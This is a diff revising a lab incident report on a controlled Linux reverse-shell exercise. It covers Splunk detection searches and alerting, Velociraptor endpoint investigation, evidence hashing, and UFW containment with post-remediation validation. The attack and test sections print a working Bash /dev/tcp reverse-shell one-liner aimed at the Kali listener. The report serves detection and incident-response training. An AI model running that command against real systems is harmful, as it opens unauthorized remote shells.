@@ -1,68 +1,48 @@
-# Attack 6 — Linux Reverse Shell
-## Security Incident Investigation, Threat Detection and DFIR Report
+# Linux Reverse Shell
 
-| Report field | Details |
-|---|---|
-| Project | Linux Attacks — SOC Detection and Response Platform |
-| Attack number | 06 |
-| Attack name | Linux Reverse Shell |
-| Report type | Security Incident Investigation and DFIR |
-| Investigation date | 28 November 2026 |
-| Timezone | IST (UTC+05:30) |
-| Target operating system | Ubuntu Linux ARM64 |
-| Attacker operating system | Kali Linux |
-| SIEM | Splunk Enterprise |
-| Endpoint investigation platform | Velociraptor |
-| Report stage | Stage 15 — Final Reporting and Documentation |
+## Reverse-shell behavior
 
----
+A reverse shell is a remote command-execution technique in which the target endpoint initiates an outbound connection to an attacker-controlled system. Once the connection is established, the attacker can interact with a shell running on the target through that communication channel.
 
-# 1. Executive Summary
+Unlike a connection initiated directly by an attacker to a listening service on the target, a reverse shell originates from the target. This can allow the connection to use outbound network paths that may be permitted by the target's firewall policy.
 
-This investigation documents a controlled Linux reverse-shell attack conducted against an Ubuntu Linux endpoint from a Kali Linux attacker machine.
+Potential impacts include:
 
-The objective was to demonstrate how an attacker can establish an outbound TCP connection from a compromised Linux endpoint to an attacker-controlled listener and obtain interactive command execution. The exercise also evaluated the endpoint's ability to generate security telemetry, Splunk's ability to identify suspicious activity, Velociraptor's role in endpoint investigation, and the effectiveness of firewall-based containment.
+- Unauthorized remote command execution.
+- Access to local files and system information.
+- Execution of reconnaissance commands.
+- Attempts to obtain higher privileges.
+- Attempts at lateral movement or persistence.
+- Communication with an external command-and-control endpoint.
 
-During the original simulation, a reverse-shell connection was successfully established from the Ubuntu target to the Kali listener over TCP port `4444`. The attacker obtained an interactive shell under the dedicated `soc_test` account. The investigation confirmed command execution under that account but did not establish successful privilege escalation to root.
+# 1 MITRE ATT&CK mapping
 
-The activity was investigated using Linux authentication logs, auditd telemetry, AppArmor events, endpoint process and network inspection, and Splunk searches. A scheduled Splunk alert named **Linux - Reverse Shell Detection** was confirmed to have triggered.
+| Technique | Technique ID | Observed relevance |
+|:---|:---|:---|
+| Command and Scripting Interpreter: Unix Shell | T1059.004 | Bash was used to execute commands through the interactive shell. |
+| Non-Application Layer Protocol | T1095 | The reverse-shell communication used a direct TCP connection. |
 
-Following the investigation, the endpoint was contained by applying an outbound UFW rule denying traffic to the known Kali attacker IP address. A subsequent reverse-shell attempt was unsuccessful. The firewall's DROP counter recorded the blocked traffic, while legitimate SSH, Splunk Forwarder and Velociraptor connectivity remained available.
+These mappings describe the observed shell execution and network behavior.
 
-The investigation preserved the collected forensic evidence and recorded SHA-256 hashes for six evidence files.
 
-**Overall result:** The original controlled reverse-shell attack was successfully demonstrated and investigated. The tested outbound connection to the known attacker address was subsequently blocked and post-remediation validation was successful.
+# 2. Summary
 
-# 2. Project Objective
+A controlled Linux reverse-shell attack was conducted from a Kali Linux machine against an Ubuntu Linux endpoint. The target initiated an outbound TCP connection to the attacker-controlled listener on port `4444`, providing interactive shell access under the dedicated `soc_test` account (UID `1003`). The collected evidence confirmed command execution but did not establish successful privilege escalation to root.
 
-The objective of this attack scenario was to complete the security operations lifecycle for a Linux reverse-shell incident.
+The activity was investigated using Linux authentication logs, auditd telemetry, AppArmor events, endpoint process and network inspection, Splunk searches, and Velociraptor. The scheduled Splunk alert **Linux - Reverse Shell Detection** was confirmed to have triggered.
 
-The investigation covered:
+The endpoint was subsequently configured to deny outbound traffic to the known Kali attacker IP address using UFW. A later reverse-shell attempt to that destination was unsuccessful. The firewall DROP counter recorded matching traffic, while the tested SSH, Splunk Forwarder, and Velociraptor connections remained available.
 
-1. Understanding the reverse-shell technique and its impact.
-2. Preparing the Kali attacker and Ubuntu target environments.
-3. Executing a controlled reverse-shell simulation.
-4. Verifying the resulting endpoint activity.
-5. Monitoring the attack telemetry in Splunk.
-6. Developing and validating SPL-based detection searches.
-7. Configuring and validating a Splunk alert.
-8. Conducting endpoint threat hunting using Velociraptor.
-9. Performing digital forensics and incident response.
-10. Preserving forensic evidence and verifying integrity.
-11. Containing the incident and investigating its scope.
-12. Applying remediation and security hardening.
-13. Validating the effectiveness of the remediation.
-14. Integrating the attack into the Linux SOC dashboard.
-15. Preparing the final incident report and documentation.
+Six evidence files were preserved with recorded SHA-256 hashes.
 
-The exercise was performed in the controlled virtual laboratory environment and was limited to the designated attacker and target systems.
+**Outcome:** The original reverse-shell attack succeeded and was investigated. The tested connection to the known attacker address was blocked during post-remediation validation.
 
 # 3. Environment and Architecture
 
 ## 3.1 Laboratory infrastructure
 
 | Component | Configuration |
-|---|---|
+|:---|:---|
 | Attacker machine | Kali Linux |
 | Attacker IP address | `192.168.64.6` |
 | Target machine | Ubuntu Linux ARM64 |
@@ -71,7 +51,7 @@ The exercise was performed in the controlled virtual laboratory environment and 
 | Target account | `soc_test` |
 | Target account UID | `1003` |
 | Network interface | `enp0s1` |
-| Reverse-shell destination port | TCP `4444` |
+| Reverse-shell destination | TCP `4444` |
 | SIEM platform | Splunk Enterprise |
 | Splunk server IP | `192.168.64.1` |
 | Splunk receiving port | TCP `9997` |
@@ -80,77 +60,40 @@ The exercise was performed in the controlled virtual laboratory environment and 
 | Velociraptor server IP | `192.168.64.1` |
 | Velociraptor server port | TCP `8002` |
 
-## 3.2 Security telemetry
+## 3.2 Telemetry sources
 
-The investigation used the following telemetry sources:
-
-| Telemetry source | Investigation purpose |
-|---|---|
-| `/var/log/auth.log` | Authentication, sudo execution and session activity |
-| Linux auditd | Process execution, system calls, user activity and security events |
+| Source | Investigation use |
+|:---|:---|
+| `/var/log/auth.log` | Authentication, sudo execution, and session activity |
+| Linux auditd | Process execution, system calls, user activity, and security events |
 | AppArmor audit events | Mandatory access-control denials |
 | UFW / iptables counters | Firewall enforcement and blocked outbound traffic |
 | Endpoint process inspection | Shell and process investigation |
 | Endpoint network inspection | Active TCP connection investigation |
-| Splunk | Centralized security event analysis and detection |
+| Splunk | Centralized event analysis and detection |
 | Velociraptor | Endpoint hunting and forensic investigation |
 
 The relevant Splunk sourcetypes used in the searches included `auth-3` and `linux:audit`.
 
-# 4. Attack Description
 
-## 4.1 What is a reverse shell?
 
-A reverse shell is a remote command-execution technique in which the target endpoint initiates an outbound connection to an attacker-controlled system.
+# 4. Attack Preparation
 
-Unlike a traditional remote-access connection where the attacker connects directly to a listening service on the target, a reverse shell causes the target to establish the connection outward.
+## 4.1 Attacker preparation — Kali Linux
 
-After the connection is established, the attacker can interact with a shell running on the target through the established communication channel.
+The Kali machine was prepared to receive an incoming TCP connection on port `4444`. A listener was started at approximately **28 November 2026, 14:34:06 IST** and remained available for the controlled exercise.
 
-Potential security impacts include:
+The original report records that the listener was started, but does not preserve the exact listener startup command. No command has been added here because it cannot be verified from the recorded evidence.
 
-- Unauthorized remote command execution.
-- Unauthorized access to local files and system information.
-- Execution of reconnaissance commands.
-- Further exploitation of local privileges.
-- Attempted lateral movement or persistence.
-- Communication with an external command-and-control endpoint.
+## 4.2 Target preparation — Ubuntu Linux
 
-## 4.2 MITRE ATT&CK mapping
+The Ubuntu endpoint was the target of the simulation. The test used the dedicated `soc_test` account (UID `1003`) and the endpoint's configured shell environment. Network communication between the target (`192.168.64.5`) and Kali (`192.168.64.6`) was used for the test connection.
 
-| Technique | Technique ID | Relevance |
-|---|---|---|
-| Command and Scripting Interpreter: Unix Shell | T1059.004 | Bash was used to execute commands through the interactive shell. |
-| Non-Application Layer Protocol | T1095 | The reverse-shell communication used a direct TCP connection. |
-
-These mappings describe the observed shell execution and network behavior.
-
-## 4.3 Attack prerequisites
-
-The controlled simulation required:
-
-- A Kali Linux attacker machine.
-- An Ubuntu Linux target machine.
-- Network connectivity between the two systems.
-- A TCP listener on the Kali machine.
-- A shell-capable environment on Ubuntu.
-- A test account named `soc_test`.
-- Relevant authentication and audit telemetry.
-- A configured Splunk monitoring pipeline.
+Authentication and audit telemetry were available for investigation, and the endpoint was monitored through Splunk Enterprise and Velociraptor.
 
 # 5. Attack Execution
 
-## 5.1 Attacker preparation
-
-The Kali machine was configured to listen for an incoming TCP connection on port `4444`.
-
-The listener was started at approximately:
-
-**28 November 2026 — 14:34:06 IST**
-
-The listener was used only for the controlled laboratory exercise.
-
-## 5.2 Reverse-shell execution on Ubuntu
+## 5.1 Reverse-shell command
 
 The following command was executed on the Ubuntu target:
 
@@ -158,26 +101,20 @@ The following command was executed on the Ubuntu target:
 /usr/bin/timeout 60s bash -c 'bash -i >& /dev/tcp/192.168.64.6/4444 0>&1'
 ```
 
-Command details:
-
-| Parameter | Description |
-|---|---|
+| Command element | Function |
+|:---|:---|
 | `/usr/bin/timeout` | Limits the execution duration. |
-| `60s` | Original execution timeout. |
+| `60s` | Sets the execution timeout. |
 | `bash -c` | Executes the supplied shell command. |
 | `bash -i` | Starts an interactive Bash shell. |
 | `/dev/tcp/192.168.64.6/4444` | Uses Bash TCP redirection to connect to the Kali listener. |
 | `0>&1` | Redirects standard input to the connection. |
 
-The command was executed at approximately:
+The command was executed at approximately **28 November 2026, 14:35:06 IST**.
 
-**28 November 2026 — 14:35:06 IST**
+## 5.2 Execution result
 
-## 5.3 Attack result
-
-The Kali listener successfully received an incoming connection from the Ubuntu endpoint.
-
-An interactive shell was established under the following account:
+The Kali listener received an incoming connection from the Ubuntu endpoint. An interactive shell was established under the following account:
 
 ```text
 soc_test@amit-QEMU-Virtual-Machine:/home/victim$
@@ -198,29 +135,17 @@ soc_test
 
 The account was associated with UID `1003`.
 
-**Attack execution result:** Successful reverse-shell establishment and interactive command execution.
+**Execution result:** The reverse shell was successfully established and interactive command execution was obtained.
 
-**Privilege escalation result:** No successful root-level privilege escalation was established by the collected evidence.
+**Privilege escalation:** The collected evidence did not establish successful root-level privilege escalation.
 
 # 6. Attack Effect Verification
 
-Following execution, the Ubuntu endpoint was inspected to identify the effects of the attack.
-
-The investigation focused on:
-
-- Authentication and sudo activity.
-- Process execution.
-- Shell activity.
-- Active TCP connections.
-- Audit events.
-- AppArmor enforcement.
-- Potential persistence or unauthorized system changes.
+The Ubuntu endpoint was inspected after execution to assess authentication activity, process state, network connections, audit events, and possible persistence.
 
 ## 6.1 Authentication and sudo activity
 
-The authentication journal recorded the opening of a sudo session for `soc_test` at approximately `14:35:06 IST`.
-
-The corresponding command was recorded as:
+The authentication journal recorded the opening of a sudo session for `soc_test` at approximately `14:35:06 IST`. The associated command was recorded as:
 
 ```text
 /usr/bin/timeout 60s bash -c bash -i >& /dev/tcp/192.168.64.6/4444 0>&1
@@ -232,13 +157,11 @@ The sudo session closed at approximately:
 28 November 2026 14:36:06 IST
 ```
 
-This confirms that the original test session was not continuously active after its recorded closure.
+This establishes that the recorded sudo session had closed by that time.
 
-## 6.2 Process investigation
+## 6.2 Process inspection
 
-The endpoint was inspected for remaining processes associated with the reverse-shell activity.
-
-The investigation included process inspection using:
+The endpoint was checked for remaining processes associated with the reverse-shell activity:
 
 ```bash
 ps -ef | grep -E '[s]oc_test|[b]ash -i|[t]imeout 60'
@@ -246,7 +169,7 @@ ps -ef | grep -E '[s]oc_test|[b]ash -i|[t]imeout 60'
 
 The available evidence did not establish a persistent reverse-shell process after the original session ended.
 
-## 6.3 Network connection investigation
+## 6.3 Network connection inspection
 
 The endpoint was checked for active TCP connections involving port `4444`:
 
@@ -262,14 +185,12 @@ No active connection on port 4444
 
 The check was performed at approximately `14:37:46 IST`.
 
-## 6.4 AppArmor investigation
+## 6.4 AppArmor event
 
 The audit records contained an AppArmor denial involving the `hostname` process.
 
-Relevant event details:
-
 | Field | Recorded value |
-|---|---|
+|:---|:---|
 | Timestamp | `14:36:12.767 IST` |
 | Process | `hostname` |
 | Executable | `/usr/bin/hostname` |
@@ -284,20 +205,16 @@ Relevant event details:
 | Result | Denied |
 | Error | `EACCES` |
 
-The event demonstrated that AppArmor denied the recorded network-related operation for the `hostname` process.
+AppArmor denied the recorded network-related operation for the `hostname` process. This was an additional security-control observation; it did not prevent the original reverse-shell establishment, which had already succeeded.
 
-This denial is an additional security-control observation. It does not mean that AppArmor prevented the original reverse-shell establishment, because the original interactive shell had already been successfully established.
+# 7. Splunk Monitoring and Detection
 
-# 7. Splunk Monitoring and Log Analysis
-
-## 7.1 Splunk telemetry
+## 7.1 Ingested telemetry
 
 The Ubuntu endpoint forwarded relevant telemetry to Splunk Enterprise.
 
-The investigation used:
-
 | Field | Value |
-|---|---|
+|:---|:---|
 | Index | `main` |
 | Host | `amit-QEMU-Virtual-Machine` |
 | Authentication sourcetype | `auth-3` |
@@ -306,9 +223,9 @@ The investigation used:
 | Attacker IP | `192.168.64.6` |
 | Destination port | `4444` |
 
-The searches used restricted time windows to correlate events with the current attack exercise rather than unrelated historical activity.
+The searches used restricted time windows to correlate events with the attack exercise.
 
-## 7.2 Original reverse-shell activity search
+## 7.2 Original reverse-shell activity
 
 The following SPL search was used to identify the original reverse-shell command in authentication telemetry:
 
@@ -322,7 +239,7 @@ earliest="11/28/2026:14:34:30" latest="11/28/2026:14:38:00"
 
 The search targeted the original attack window and the known attacker address and destination port.
 
-## 7.3 Sudo and session activity search
+## 7.3 Sudo and session activity
 
 The following search was used to review authentication and sudo activity associated with the incident:
 
@@ -336,7 +253,7 @@ earliest="11/28/2026:14:34:30" latest="11/28/2026:14:38:00"
 
 This search supported correlation of the reverse-shell command with the account session lifecycle.
 
-## 7.4 Network and AppArmor audit search
+## 7.4 Network and AppArmor audit events
 
 The following search was used to review relevant audit telemetry:
 
@@ -350,11 +267,9 @@ earliest="11/28/2026:14:35:00" latest="11/28/2026:14:37:00"
 
 The investigation identified the AppArmor denial associated with the `hostname` process.
 
-## 7.5 Post-remediation attempt search
+## 7.5 Post-remediation attempt
 
-A second reverse-shell attempt was recorded after the firewall remediation.
-
-The following SPL search was used:
+A second reverse-shell attempt was recorded after firewall remediation. The following search was used to locate the command attempt:
 
 ```spl
 index=main host="amit-QEMU-Virtual-Machine" sourcetype="auth-3"
@@ -370,66 +285,53 @@ The search returned the post-remediation command attempt at approximately:
 2026-11-28 15:13:53.411 IST
 ```
 
-The authentication event establishes that the command was attempted. The firewall DROP counter and failed connectivity test establish the blocking result.
+The authentication event establishes that the command was attempted. The firewall DROP counter and failed connectivity test provide the evidence that the connection was blocked.
 
-# 8. Splunk Detection and Alert Configuration
+## 7.6 Detection objective and alert
 
-## 8.1 Detection objective
+The detection objective was to identify suspicious reverse-shell activity by correlating shell execution, remote address and port indicators, and relevant authentication and audit events.
 
-The detection objective was to identify suspicious reverse-shell command execution involving:
-
-- Shell execution through Bash.
-- A known remote IP address.
-- A suspicious destination port.
-- Relevant authentication and audit events.
-- Activity occurring within the controlled attack time window.
-
-The detection investigation used the `auth-3` and `linux:audit` telemetry sources.
-
-## 8.2 Splunk alert
-
-| Alert property | Recorded configuration |
-|---|---|
+The investigation used the `auth-3` and `linux:audit` telemetry sources.
+| Setting | Configured value |
+|:---|:---|
 | Alert name | `Linux - Reverse Shell Detection` |
 | Alert type | Scheduled |
-| Severity | High |
-| Trigger action | Digest |
-| Trigger validation | Confirmed |
-| Observed trigger time | Approximately `14:44 IST` |
+| Schedule | Every five minutes (`*/5 * * * *`) |
+| Time range in alert editor | Last 15 minutes |
+| SPL search window | Last 10 minutes (`earliest=-10m`) |
+| Trigger condition | Number of results greater than 0 |
+| Trigger setting | Once |
+| Throttling | 10 minutes |
+| Action | Add to Triggered Alerts |
+| Permissions | Private |
+| severity | High |
+| Expiration | 24 hours |
 
-The scheduled alert was confirmed to have triggered following the original attack exercise.
 
-The available investigation record confirms the trigger. It does not independently establish successful email delivery.
+The scheduled alert was confirmed to have triggered following the original attack exercise. The available investigation record does not independently establish successful email delivery.
 
-## 8.3 Detection limitations
+## 7.7 Detection limitations
 
-The searches in this investigation use known attack indicators, including the attacker IP and port `4444`.
+The searches used known indicators from this controlled simulation, including the attacker IP address and port `4444`. These indicators are useful for validating the exercise, but a production detection should not depend exclusively on a single IP address or port.
 
-These indicators are useful for validating this controlled simulation, but a production-quality reverse-shell detection should not depend exclusively on one IP address or port.
+Further detection engineering could correlate:
 
-Potential detection improvements include correlation of:
-
-- Suspicious shell execution.
+- Suspicious shell execution and process ancestry.
 - Unusual outbound TCP connections.
-- Process ancestry and execution context.
 - Shell processes running under unexpected accounts.
 - Authentication activity associated with unusual command execution.
-- Network connections to uncommon external destinations.
+- Connections to uncommon external destinations.
 
-These are recommendations for future detection engineering, not claims that all these conditions were implemented in the current alert.
+These are recommendations for future detection development; they are not claims that all these conditions were implemented in the current alert.
 
-# 9. Velociraptor Threat Hunting
+# 8. Velociraptor Endpoint Investigation
 
-## 9.1 Investigation objective
+Velociraptor was used to investigate the Ubuntu endpoint and examine activity relevant to the reverse-shell incident. The Velociraptor client was confirmed to be running on the endpoint.
 
-Velociraptor was used as the endpoint investigation platform to examine the Ubuntu machine and collect evidence relevant to the reverse-shell incident.
+The investigation covered:
 
-The Velociraptor client was confirmed to be running on the Ubuntu endpoint.
-
-The investigation focused on the following areas:
-
-| Investigation area | Purpose |
-|---|---|
+| Area | Investigation purpose |
+|:---|:---|
 | Process activity | Identify shell and related process execution. |
 | Account activity | Examine the `soc_test` account and associated activity. |
 | Network connections | Identify active or remaining connections involving port `4444`. |
@@ -437,33 +339,15 @@ The investigation focused on the following areas:
 | Persistence | Look for evidence of continuing unauthorized access. |
 | Endpoint state | Assess the target after the original attack session. |
 
-## 9.2 Endpoint hunting findings
+The endpoint findings were correlated with the authentication journal, audit records, process inspection, and network inspection. The investigation established that the original command ran under `soc_test`, the interactive shell was successfully established, the recorded sudo session closed, and no active connection on port `4444` or persistent reverse-shell process was established by the later checks.
 
-The endpoint investigation was correlated with the authentication journal, audit records, process inspection and network inspection.
+The available    evidence does not preserve the complete executed VQL query text or a full exported hunt definition. Accordingly, this report records the investigation scope and findings without inventing VQL queries or claiming that illustrative queries were executed.
 
-The investigation established:
+# 9. Digital Forensics and Impact Assessment
 
-- The original reverse-shell command was executed under `soc_test`.
-- The original interactive shell was successfully established.
-- The original sudo session closed.
-- No active connection on port `4444` was found during the post-execution check.
-- The inspected evidence did not establish a persistent reverse-shell process.
+## 9.1 Evidence correlation
 
-## 9.3 VQL workflow documentation
-
-The project uses VQL for Velociraptor endpoint hunting and forensic collection.
-
-The available Attack 6 evidence records establish the endpoint investigation findings, but do not preserve the complete executed VQL query text or a full exported hunt definition.
-
-For evidence integrity, this report does not invent VQL queries or claim that illustrative queries were executed. The original Velociraptor hunt/export should be retained as the authoritative query record if it is available in the Velociraptor server.
-
-The documented hunting scope and findings above describe the endpoint investigation performed and correlated during this incident.
-
-# 10. Digital Forensics and Incident Investigation
-
-## 10.1 Evidence correlation
-
-The investigation correlated the following evidence sources:
+The investigation correlated the following evidence:
 
 1. Kali listener activity.
 2. Ubuntu reverse-shell execution command.
@@ -475,9 +359,9 @@ The investigation correlated the following evidence sources:
 8. Splunk search results.
 9. Post-remediation authentication and firewall evidence.
 
-This correlation allowed the original attack activity to be distinguished from the later post-remediation test.
+This correlation distinguished the original attack from the later post-remediation test.
 
-## 10.2 Scope and impact assessment
+## 9.2 Scope and impact
 
 | Investigation question | Finding |
 |---|---|
@@ -491,25 +375,15 @@ This correlation allowed the original attack activity to be distinguished from t
 | Was the known attacker destination blocked after remediation? | Yes. |
 | Was legitimate management connectivity retained? | Yes, according to the recorded connectivity tests. |
 
-## 10.3 Incident impact
-
 The demonstrated impact was unauthorized interactive command execution under the dedicated `soc_test` account.
 
-The available evidence did not establish:
+The examined evidence did not establish root-level access, a persistent reverse-shell process, a continuing connection after the original session, a confirmed persistence mechanism, or confirmed data exfiltration. These conclusions are limited to the artifacts and time windows examined during this investigation.
 
-- Root-level access.
-- A persistent reverse-shell process.
-- A continuing connection after the original session.
-- A confirmed persistence mechanism.
-- Confirmed data exfiltration.
+# 10. Evidence Preservation and Integrity
 
-These conclusions are limited to the artifacts and time windows examined during this investigation.
+## 10.1 Evidence inventory
 
-# 11. Evidence Preservation and Integrity Verification
-
-The investigation preserved the following evidence files.
-
-## 11.1 Evidence inventory
+The investigation preserved the following evidence files:
 
 | Evidence file | Size | SHA-256 |
 |---|---:|---|
@@ -520,73 +394,59 @@ The investigation preserved the following evidence files.
 | `us.csv` | 3,251 bytes | `40f1aa5de8a64dac07c2fd74d324e97e366d2dc77e869f287e97f5833a884f32` |
 | `splUb.csv` | 9,262 bytes | `99b329bb99cec85fd2c3008c70d5fb7194ba605951f1a648291e460c1e832323` |
 
-## 11.2 Evidence purpose
+## 10.2 Evidence description
 
 | File | Evidence purpose |
 |---|---|
-| `ub6.txt` | Consolidated Attack 6 execution, endpoint inspection and investigation record. |
+| `ub6.txt` | Consolidated    execution, endpoint inspection, and investigation record. |
 | `AuthenticationLog.csv` | Authentication and session telemetry. |
 | `psl6.csv` | Process-related evidence. |
 | `Net.csv` | Network-related evidence. |
 | `us.csv` | User/account-related evidence. |
 | `splUb.csv` | Splunk-collected Ubuntu telemetry. |
 
-## 11.3 Integrity considerations
+## 10.3 Integrity verification
 
-SHA-256 hashes were recorded for the six evidence files to support integrity verification.
+SHA-256 hashes were recorded for all six evidence files. The recorded values should be compared with the files retained in the final evidence directory. If a file is modified, regenerated, or copied through a process that changes its contents, its hash must be recalculated and the evidence manifest updated.
 
-The recorded values should be compared against the files retained in the final evidence directory. If any file is modified, regenerated or copied through a process that changes its contents, its hash must be recalculated and the evidence manifest updated.
+# 11. Incident Response
 
-# 12. Incident Response
+## 11.1 Identification
 
-## 12.1 Incident identification
+The original reverse-shell activity was identified by correlating the executed command, authentication activity, audit events, and network-related evidence. The successful interactive shell established that the controlled attack had achieved its intended objective.
 
-The original reverse-shell activity was identified through the correlation of the executed command, authentication activity, audit events and network-related evidence.
+## 11.2 Containment
 
-The successful interactive shell established that the controlled attack had achieved its intended objective.
+The original session was no longer active during the subsequent endpoint inspection. The known attacker destination was then restricted using UFW to prevent further outbound connections from the Ubuntu endpoint to the Kali attacker IP address.
 
-## 12.2 Containment
+## 11.3 Eradication
 
-The original session was no longer active during the subsequent endpoint inspection.
-
-The known attacker destination was then restricted using UFW.
-
-The containment objective was to prevent the Ubuntu endpoint from initiating further outbound connections to the known Kali attacker IP.
-
-## 12.3 Eradication
-
-The original reverse-shell command was time-limited. The recorded sudo session closed, and the subsequent process and socket checks did not establish a remaining reverse-shell process or active connection.
-
-The available evidence did not identify a persistence mechanism requiring removal.
+The original reverse-shell command was time-limited. The recorded sudo session closed, and subsequent process and socket checks did not establish a remaining reverse-shell process or active connection. The available evidence did not identify a persistence mechanism requiring removal.
 
 The dedicated `soc_test` account was retained rather than unnecessarily deleting or disabling it.
 
-## 12.4 Recovery
+## 11.4 Recovery
 
-After applying the outbound restriction, the required laboratory management connections were checked.
-
-The following services remained reachable:
+After the outbound restriction was applied, the required laboratory management connections were checked. The following services remained available:
 
 - Splunk receiver on TCP `9997`.
 - Velociraptor server on TCP `8002`.
 - SSH access from the Kali machine to the Ubuntu endpoint.
 
-The endpoint therefore retained its required monitoring and administration functionality.
+The endpoint retained its required monitoring and administration functionality during the recorded checks.
 
-# 13. Remediation and Security Hardening
+# 12. Remediation and Security Hardening
 
-## 13.1 Root cause
+## 12.1 Root cause
 
-The original attack succeeded because the target endpoint was able to initiate an outbound TCP connection to the attacker-controlled listener, and the shell command successfully used that connection for interactive command execution.
+The original attack succeeded because the target endpoint could initiate an outbound TCP connection to the attacker-controlled listener, and the shell command used that connection for interactive command execution.
 
-The specific remediation applied in this exercise was to deny outbound traffic to the known attacker IP.
+The remediation applied in this exercise was to deny outbound traffic to the known attacker IP address.
 
-## 13.2 UFW configuration
-
-The Ubuntu firewall was configured with the following policy:
+## 12.2 UFW configuration
 
 | Firewall setting | Configuration |
-|---|---|
+|:---|:---|
 | UFW status | Active |
 | Default incoming policy | Deny |
 | Default outgoing policy | Allow |
@@ -601,11 +461,11 @@ The outbound restriction was applied using:
 sudo ufw deny out to 192.168.64.6
 ```
 
-The rule specifically restricted outbound traffic to the Kali attacker address.
+The rule restricted outbound traffic to the Kali attacker address.
 
-## 13.3 Firewall enforcement evidence
+## 12.3 Firewall enforcement evidence
 
-The following command was used to inspect the UFW output chain:
+The UFW output chain was inspected using:
 
 ```bash
 sudo iptables -L ufw-user-output -n -v --line-numbers
@@ -621,34 +481,30 @@ num  pkts  bytes  target  prot  opt  in  out  source       destination
 1    8     480    DROP    all   --   *   *    0.0.0.0/0    192.168.64.6
 ```
 
-The recorded counter of eight packets and 480 bytes provides evidence that traffic matching the outbound DROP rule was processed.
+The counter of eight packets and 480 bytes shows that traffic matching the outbound DROP rule was processed.
 
-## 13.4 Additional security recommendations
+## 12.4 Further hardening recommendations
 
-The following controls are recommended for stronger protection:
-
-- Maintain restrictive outbound network policies where operationally practical.
+- Apply restrictive outbound network policies where operationally practical.
 - Monitor unusual outbound TCP connections.
 - Alert on suspicious shell execution and unexpected process ancestry.
 - Monitor sudo and privileged command execution.
 - Maintain auditd and AppArmor enforcement.
 - Review unexpected user sessions and shell processes.
-- Retain centralized authentication, audit and endpoint telemetry.
+- Retain centralized authentication, audit, and endpoint telemetry.
 - Periodically test firewall rules against authorized laboratory scenarios.
 
-The applied rule is a targeted restriction for the known attacker IP. It does not prevent all possible reverse-shell connections to arbitrary destinations.
+The applied rule is a targeted restriction for the known attacker IP. It does not prevent all possible reverse-shell connections to other destinations.
 
-# 14. Post-Remediation Validation
+# 13. Post-Remediation Validation
 
-Post-remediation validation was performed to verify that the known attacker destination was blocked while legitimate system functionality remained available.
+Validation checked whether the known attacker destination was blocked while required management and monitoring services remained available.
 
-## 14.1 Outbound connectivity test
+## 13.1 Outbound connectivity test
 
-The endpoint attempted to connect to the Kali system on TCP port `4444`.
+The endpoint attempted to connect to the Kali system on TCP port `4444`. The connection did not succeed and timed out.
 
-The connection did not succeed and timed out.
-
-## 14.2 Post-remediation reverse-shell attempt
+## 13.2 Reverse-shell test
 
 The following command was used for the controlled post-remediation test:
 
@@ -664,9 +520,9 @@ Observed result:
 Exit code: 124
 ```
 
-The timeout exit code indicates that the test command reached its configured timeout. The exit code alone does not establish firewall enforcement; the firewall DROP counter provides the corresponding enforcement evidence.
+Exit code `124` indicates that the command reached its configured timeout. The exit code alone does not establish firewall enforcement; the firewall DROP counter provides the corresponding enforcement evidence.
 
-## 14.3 Splunk verification
+## 13.3 Splunk verification
 
 The post-remediation command attempt was found in Splunk at approximately:
 
@@ -674,23 +530,21 @@ The post-remediation command attempt was found in Splunk at approximately:
 2026-11-28 15:13:53.411 IST
 ```
 
-This confirmed that the test attempt was recorded in the centralized telemetry.
+This confirmed that the test attempt was recorded in centralized telemetry.
 
-## 14.4 Legitimate connectivity validation
+## 13.4 Legitimate connectivity checks
 
-The following connectivity checks were successful:
-
-| Connection | Result |
-|---|---|
+| Connection | Recorded result |
+|:---|:---|
 | Ubuntu to Mac Velociraptor server, TCP `8002` | Successful |
 | Ubuntu to Mac Splunk receiver, TCP `9997` | Established |
 | Kali to Ubuntu SSH | Successful |
 | Ubuntu to Kali TCP `4444` after remediation | Blocked / timed out |
 
-## 14.5 Validation summary
+## 13.5 Validation result
 
-| Security control | Validation result |
-|---|---|
+| Control or test | Result |
+|:---|:---|
 | Outbound restriction to known attacker IP | Applied |
 | Firewall DROP counter | 8 packets / 480 bytes |
 | Post-remediation reverse-shell attempt | Unsuccessful |
@@ -699,74 +553,28 @@ The following connectivity checks were successful:
 | Velociraptor connectivity | Retained |
 | SSH administration | Retained |
 
-**Post-remediation result:** The tested connection to the known Kali attacker IP was blocked, and the required management and monitoring connectivity remained functional.
+**Result:** The tested connection to the known Kali attacker IP was blocked, while the required management and monitoring connections remained functional.
 
-# 15. Splunk SOC Dashboard Integration
+# 14. Splunk Dashboard 
 
-The Attack 6 investigation was integrated into the consolidated dashboard:
+**Dashboard:** `Linux SOC - Attack Detection & Response`
 
-**Dashboard name:** `Linux SOC - Attack Detection & Response`
+| Dashboard panel | Purpose |
+|:---|:---|
+|    - Reverse Shell Execution | Displays the original reverse-shell execution evidence. |
+|    - Post-Remediation Reverse-Shell Attempt | Displays the later attempt after the firewall restriction. |
+|    - Sudo and Session Activity | Displays sudo execution and session lifecycle events. |
+|    - Network Connection and AppArmor Denial | Displays relevant audit and network-related security events. |
 
-The following Attack 6 panels were created:
+The dashboard was recorded as complete at Stage 14. It provides a consolidated view of the original attack, authentication activity, post-remediation testing, and related network security events.
 
-| Panel | Purpose |
-|---|---|
-| Attack 6 - Reverse Shell Execution | Displays the original reverse-shell execution evidence. |
-| Attack 6 - Post-Remediation Reverse-Shell Attempt | Displays the later attempt after the firewall restriction. |
-| Attack 6 - Sudo and Session Activity | Displays sudo execution and session lifecycle events. |
-| Attack 6 - Network Connection and AppArmor Denial | Displays relevant audit and network-related security events. |
+# 15. Learning 
 
-The dashboard was declared complete at Stage 14.
-
-The dashboard provides a consolidated view of original attack activity, authentication behavior, post-remediation testing and relevant network security events.
-
-# 16. Lessons Learned
-
-The investigation demonstrated several important security operations principles:
-
-1. Reverse shells can use outbound connections, so monitoring only inbound traffic is insufficient.
-2. Authentication and audit telemetry can provide useful evidence of shell execution and account activity.
-3. Correlating SIEM events with endpoint process and network inspection improves incident confidence.
-4. AppArmor can generate useful evidence when a process attempts an operation outside its permitted profile.
-5. A targeted outbound firewall restriction can contain communication to a known attacker destination.
+1. Reverse shells use outbound connections; monitoring inbound traffic alone is insufficient.
+2. Authentication and audit telemetry can provide evidence of shell execution and account activity.
+3. Correlating SIEM events with endpoint process and network inspection strengthens investigation findings.
+4. AppArmor can record operations denied by an application's security profile.
+5. A targeted outbound firewall rule can contain communication to a known attacker destination.
 6. Post-remediation testing must verify both security enforcement and legitimate service availability.
-7. Forensic evidence should be preserved and integrity-checked before final reporting.
